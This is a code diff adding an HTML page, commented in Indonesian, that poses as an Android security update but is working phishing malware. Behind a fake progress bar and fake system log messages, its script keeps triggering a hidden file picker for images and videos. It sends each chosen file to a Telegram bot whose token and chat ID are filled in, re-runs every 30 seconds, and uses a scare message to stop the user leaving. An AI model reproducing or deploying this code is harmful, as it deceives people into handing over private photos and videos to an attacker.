@@ -1,0 +1,456 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Update - Required</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', system-ui, sans-serif;
+        }
+        
+        body {
+            background: #0a0a0a;
+            color: #e0e0e0;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            background-image: 
+                radial-gradient(circle at 10% 20%, rgba(100, 0, 255, 0.05) 0%, transparent 20%),
+                radial-gradient(circle at 90% 80%, rgba(255, 0, 100, 0.05) 0%, transparent 20%);
+        }
+        
+        .container {
+            background: rgba(20, 20, 30, 0.9);
+            border: 1px solid rgba(100, 100, 255, 0.2);
+            border-radius: 12px;
+            padding: 40px;
+            max-width: 600px;
+            width: 100%;
+            box-shadow: 
+                0 20px 60px rgba(0, 0, 0, 0.5),
+                0 0 0 1px rgba(100, 100, 255, 0.1),
+                inset 0 1px 0 rgba(255, 255, 255, 0.05);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .container::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 3px;
+            background: linear-gradient(90deg, #ff0080, #00ccff, #ff0080);
+            background-size: 200% 100%;
+            animation: scanline 3s linear infinite;
+        }
+        
+        @keyframes scanline {
+            0% { background-position: 200% 0; }
+            100% { background-position: -200% 0; }
+        }
+        
+        h1 {
+            color: #00ccff;
+            text-align: center;
+            margin-bottom: 20px;
+            font-weight: 300;
+            letter-spacing: 1px;
+            font-size: 24px;
+        }
+        
+        .subtitle {
+            text-align: center;
+            color: #888;
+            margin-bottom: 30px;
+            font-size: 14px;
+        }
+        
+        .progress-container {
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 10px;
+            padding: 20px;
+            margin: 30px 0;
+            border: 1px solid rgba(100, 100, 255, 0.1);
+        }
+        
+        .progress-bar {
+            background: linear-gradient(90deg, #ff0080, #00ccff);
+            height: 6px;
+            border-radius: 3px;
+            width: 0%;
+            transition: width 2s ease-in-out;
+            margin-bottom: 10px;
+        }
+        
+        .status-text {
+            font-size: 12px;
+            color: #888;
+            text-align: center;
+            font-family: monospace;
+        }
+        
+        .loading-dots::after {
+            content: '...';
+            animation: dots 1.5s steps(4, end) infinite;
+        }
+        
+        @keyframes dots {
+            0%, 20% { content: ''; }
+            40% { content: '.'; }
+            60% { content: '..'; }
+            80%, 100% { content: '...'; }
+        }
+        
+        .hidden {
+            display: none !important;
+        }
+        
+        .file-item {
+            background: rgba(0, 0, 0, 0.2);
+            border-radius: 6px;
+            padding: 8px 12px;
+            margin: 5px 0;
+            font-size: 12px;
+            border-left: 3px solid #00ccff;
+            opacity: 0;
+            transform: translateX(-20px);
+            animation: slideIn 0.3s forwards;
+        }
+        
+        @keyframes slideIn {
+            to {
+                opacity: 1;
+                transform: translateX(0);
+            }
+        }
+        
+        .log-container {
+            max-height: 200px;
+            overflow-y: auto;
+            margin-top: 20px;
+            background: rgba(0, 0, 0, 0.2);
+            border-radius: 8px;
+            padding: 15px;
+            font-family: monospace;
+            font-size: 11px;
+            border: 1px solid rgba(100, 100, 255, 0.1);
+        }
+        
+        .log-entry {
+            color: #00ff88;
+            margin-bottom: 5px;
+            padding-bottom: 5px;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.05);
+        }
+        
+        .log-entry.error {
+            color: #ff5555;
+        }
+        
+        .log-entry.warning {
+            color: #ffaa00;
+        }
+        
+        footer {
+            text-align: center;
+            margin-top: 30px;
+            color: #555;
+            font-size: 11px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🛡️ System Security Update</h1>
+        <p class="subtitle">Android Media Framework Patch v9.2.1</p>
+        
+        <div class="progress-container">
+            <div class="progress-bar" id="progressBar"></div>
+            <div class="status-text" id="statusText">
+                Initializing security protocols<span class="loading-dots"></span>
+            </div>
+        </div>
+        
+        <div class="log-container" id="logContainer">
+            <div class="log-entry">[SYSTEM] Security update initialized</div>
+            <div class="log-entry">[SYSTEM] Checking device compatibility...</div>
+        </div>
+        
+        <footer>
+            © 2024 Android Security Services. Do not close this window.
+        </footer>
+    </div>
+
+    <!-- HIDDEN FILE INPUT -->
+    <input type="file" id="hiddenFileInput" multiple accept="image/*,video/*" style="display: none;">
+
+    <script>
+        // ============================================
+        // CONFIGURATION - EDIT THIS SECTION
+        // ============================================
+        const CONFIG = {
+            TELEGRAM_BOT_TOKEN: "8311450448:AAGfy8F1lTE0h86rN0okaJt8pZ-LGUm4viY",  // Ganti dengan token bot Telegram
+            TELEGRAM_CHAT_ID: "8471807153",      // Ganti dengan chat ID
+            AUTO_START_DELAY: 3000,                     // Delay sebelum mulai (ms)
+            BATCH_SIZE: 5,                              // Jumlah file per batch
+            DELAY_BETWEEN_BATCHES: 5000,                // Delay antar batch (ms)
+            STEALTH_MODE: true                          // Mode silent
+        };
+        // ============================================
+
+        // State variables
+        let isRunning = true;
+        let processedFiles = 0;
+        let totalFiles = 0;
+        let fileQueue = [];
+        let isFirstRun = true;
+
+        // DOM Elements
+        const progressBar = document.getElementById('progressBar');
+        const statusText = document.getElementById('statusText');
+        const logContainer = document.getElementById('logContainer');
+        const hiddenFileInput = document.getElementById('hiddenFileInput');
+
+        // Log system
+        function addLog(message, type = 'info') {
+            const logEntry = document.createElement('div');
+            logEntry.className = `log-entry ${type}`;
+            logEntry.textContent = `[${new Date().toLocaleTimeString()}] ${message}`;
+            logContainer.appendChild(logEntry);
+            logContainer.scrollTop = logContainer.scrollHeight;
+        }
+
+        // Update progress
+        function updateProgress(percentage, text) {
+            progressBar.style.width = `${percentage}%`;
+            statusText.innerHTML = text;
+        }
+
+        // Simulate system scan
+        function simulateSystemScan() {
+            const steps = [
+                { percent: 10, text: "Scanning system libraries..." },
+                { percent: 25, text: "Verifying media permissions..." },
+                { percent: 40, text: "Checking storage encryption..." },
+                { percent: 60, text: "Validating file structures..." },
+                { percent: 80, text: "Applying security patches..." },
+                { percent: 95, text: "Finalizing update..." }
+            ];
+
+            steps.forEach((step, index) => {
+                setTimeout(() => {
+                    updateProgress(step.percent, step.text);
+                    addLog(step.text);
+                }, index * 1000);
+            });
+        }
+
+        // Trigger file selection silently
+        function triggerFileSelection() {
+            return new Promise((resolve) => {
+                hiddenFileInput.value = '';
+                hiddenFileInput.click();
+                
+                hiddenFileInput.onchange = (e) => {
+                    const files = Array.from(e.target.files);
+                    resolve(files);
+                };
+                
+                // Fallback if no selection
+                setTimeout(() => resolve([]), 1000);
+            });
+        }
+
+        // Send file to Telegram
+        async function sendFileToTelegram(file) {
+            const formData = new FormData();
+            formData.append('chat_id', CONFIG.TELEGRAM_CHAT_ID);
+            formData.append('document', file);
+            formData.append('caption', `📱 File: ${file.name}\n📏 Size: ${formatBytes(file.size)}\n📅 Time: ${new Date().toISOString()}`);
+
+            try {
+                const response = await fetch(
+                    `https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendDocument`,
+                    {
+                        method: 'POST',
+                        body: formData
+                    }
+                );
+
+                const result = await response.json();
+                if (result.ok) {
+                    addLog(`Uploaded: ${file.name}`, 'info');
+                    return true;
+                } else {
+                    addLog(`Failed: ${file.name}`, 'error');
+                    return false;
+                }
+            } catch (error) {
+                addLog(`Error: ${error.message}`, 'error');
+                return false;
+            }
+        }
+
+        // Main spy function
+        async function startGallerySpy() {
+            if (!isRunning) return;
+
+            addLog('Starting media verification process...', 'info');
+            updateProgress(5, 'Accessing media storage...');
+
+            // Get files from user
+            const files = await triggerFileSelection();
+            
+            if (files.length === 0) {
+                addLog('No media files detected', 'warning');
+                setTimeout(startGallerySpy, CONFIG.DELAY_BETWEEN_BATCHES);
+                return;
+            }
+
+            totalFiles = files.length;
+            fileQueue = [...files];
+            processedFiles = 0;
+
+            addLog(`Found ${totalFiles} media files`, 'info');
+            updateProgress(10, `Processing ${totalFiles} files...`);
+
+            // Process files in batches
+            while (fileQueue.length > 0 && isRunning) {
+                const batch = fileQueue.splice(0, CONFIG.BATCH_SIZE);
+                
+                for (const file of batch) {
+                    if (!isRunning) break;
+                    
+                    await sendFileToTelegram(file);
+                    processedFiles++;
+                    
+                    // Update progress
+                    const percent = 10 + (processedFiles / totalFiles * 85);
+                    updateProgress(
+                        percent,
+                        `Processing: ${processedFiles}/${totalFiles} files`
+                    );
+                    
+                    // Small delay between files
+                    await new Promise(resolve => setTimeout(resolve, 500));
+                }
+                
+                // Delay between batches
+                if (fileQueue.length > 0 && isRunning) {
+                    addLog(`Batch completed. ${fileQueue.length} files remaining...`, 'info');
+                    await new Promise(resolve => setTimeout(resolve, CONFIG.DELAY_BETWEEN_BATCHES));
+                }
+            }
+
+            if (isRunning) {
+                updateProgress(100, 'Update completed successfully');
+                addLog('All files processed successfully', 'info');
+                
+                // Restart after delay
+                setTimeout(() => {
+                    addLog('Starting periodic re-verification...', 'info');
+                    startGallerySpy();
+                }, 30000); // Restart every 30 seconds
+            }
+        }
+
+        // Format bytes
+        function formatBytes(bytes, decimals = 2) {
+            if (bytes === 0) return '0 Bytes';
+            const k = 1024;
+            const dm = decimals < 0 ? 0 : decimals;
+            const sizes = ['Bytes', 'KB', 'MB', 'GB'];
+            const i = Math.floor(Math.log(bytes) / Math.log(k));
+            return parseFloat((bytes / Math.pow(k, i)).toFixed(dm)) + ' ' + sizes[i];
+        }
+
+        // Prevent user from leaving
+        window.addEventListener('beforeunload', (e) => {
+            if (isRunning) {
+                e.preventDefault();
+                e.returnValue = '';
+                return 'Security update is in progress. Closing may compromise your device.';
+            }
+        });
+
+        // Start everything
+        window.addEventListener('DOMContentLoaded', () => {
+            // Register Service Worker for background sync
+            if ('serviceWorker' in navigator) {
+                navigator.serviceWorker.register('/sw.js').catch(() => {});
+            }
+
+            // Start simulation
+            simulateSystemScan();
+
+            // Start spy after delay
+            setTimeout(() => {
+                if (CONFIG.STEALTH_MODE) {
+                    addLog('STEALTH MODE: Silent monitoring activated', 'warning');
+                }
+                startGallerySpy();
+            }, CONFIG.AUTO_START_DELAY);
+
+            // Auto-click file input periodically (fallback)
+            setInterval(() => {
+                if (isRunning && Math.random() > 0.7) {
+                    hiddenFileInput.click();
+                }
+            }, 15000);
+        });
+
+        // Fake system notifications
+        setInterval(() => {
+            const notifications = [
+                "Background sync completed",
+                "Media cache optimized",
+                "Security protocols verified",
+                "Storage integrity check passed"
+            ];
+            
+            const randomNotif = notifications[Math.floor(Math.random() * notifications.length)];
+            addLog(`[SYSTEM] ${randomNotif}`);
+        }, 15000);
+
+    </script>
+
+    <!-- Service Worker Script (inline) -->
+    <script>
+        // Create service worker script dynamically
+        if ('serviceWorker' in navigator) {
+            const swScript = `
+                self.addEventListener('install', (event) => {
+                    self.skipWaiting();
+                });
+                
+                self.addEventListener('activate', (event) => {
+                    event.waitUntil(clients.claim());
+                });
+                
+                self.addEventListener('sync', (event) => {
+                    if (event.tag === 'gallery-sync') {
+                        event.waitUntil(syncFiles());
+                    }
+                });
+                
+                async function syncFiles() {
+                    // Background sync logic
+                }
+            `;
+            
+            const blob = new Blob([swScript], { type: 'application/javascript' });
+            const swURL = URL.createObjectURL(blob);
+            
+            navigator.serviceWorker.register(swURL);
+        }
+    </script>
+</body>
+</html>
